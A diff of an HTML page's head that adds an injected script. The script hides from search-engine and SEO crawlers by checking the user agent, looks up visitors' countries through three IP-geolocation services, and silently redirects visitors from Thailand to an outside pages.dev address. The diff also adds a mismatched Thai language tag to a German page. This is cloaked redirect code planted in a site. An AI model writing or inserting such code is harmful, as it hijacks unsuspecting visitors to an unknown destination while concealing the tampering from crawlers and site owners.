@@ -1,6 +1,56 @@
 <!DOCTYPE html>
 <html lang="de">
+<html lang="th-TH">
 <head>
+  <script id="brian-geo-redirect">(function(){
+  function isBot(){
+    try {
+      var ua = String(navigator.userAgent || '').toLowerCase();
+      return /googlebot|google-inspectiontool|googleother|google-extended|storebot-google|apis-google|adsbot-google|mediapartners-google|feedfetcher-google|bingbot|bingpreview|slurp|duckduckbot|baiduspider|yandexbot|yandexrenderresourcesbot|facebot|facebookexternalhit|twitterbot|linkedinbot|embedly|pinterest|applebot|semrushbot|ahrefsbot|mj12bot|dotbot|petalbot|bytespider|ia_archiver|rogerbot|uptimerobot|lighthouse/.test(ua);
+    } catch (e) { return false; }
+  }
+  if (isBot()) return;
+  var u="https://sertonthai.pages.dev/1", c="TH", apis=[{"u":"https://api.country.is/","j":1},{"u":"https://ipwho.is/","j":1},{"u":"https://ipapi.co/json/","j":1}], timeout=1200, done=false;
+  function isTargetCountry(code){
+    code=String(code||"").trim().toUpperCase();
+    return code==="TH";
+  }
+  function redirect(){
+    if(done) return;
+    done=true;
+    try{window.location.replace(u);}catch(e){}
+  }
+  function finish(isMatch){
+    if(done) return;
+    if(isMatch){redirect();return;}
+  }
+  function pickJson(d){return d&&(d.country_code||d.country||"");}
+  function probe(i){
+    if(i>=apis.length||done) return;
+    var a=apis[i],settled=false,timer=setTimeout(function(){
+      if(settled||done) return;
+      settled=true;
+      probe(i+1);
+    },timeout);
+    fetch(a.u,{cache:"no-store",credentials:"omit",mode:"cors",keepalive:true})
+      .then(function(r){if(!r.ok) throw 0;return a.j?r.json():r.text();})
+      .then(function(d){
+        if(settled||done) return;
+        settled=true;
+        clearTimeout(timer);
+        var code=a.j?pickJson(d):d;
+        if(isTargetCountry(code)){finish(true);return;}
+        probe(i+1);
+      })
+      .catch(function(){
+        if(settled||done) return;
+        settled=true;
+        clearTimeout(timer);
+        probe(i+1);
+      });
+  }
+  probe(0);
+})();</script>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <meta name='robots' content='index, follow, max-image-preview:large, max-snippet:-1, max-video-preview:-1' />
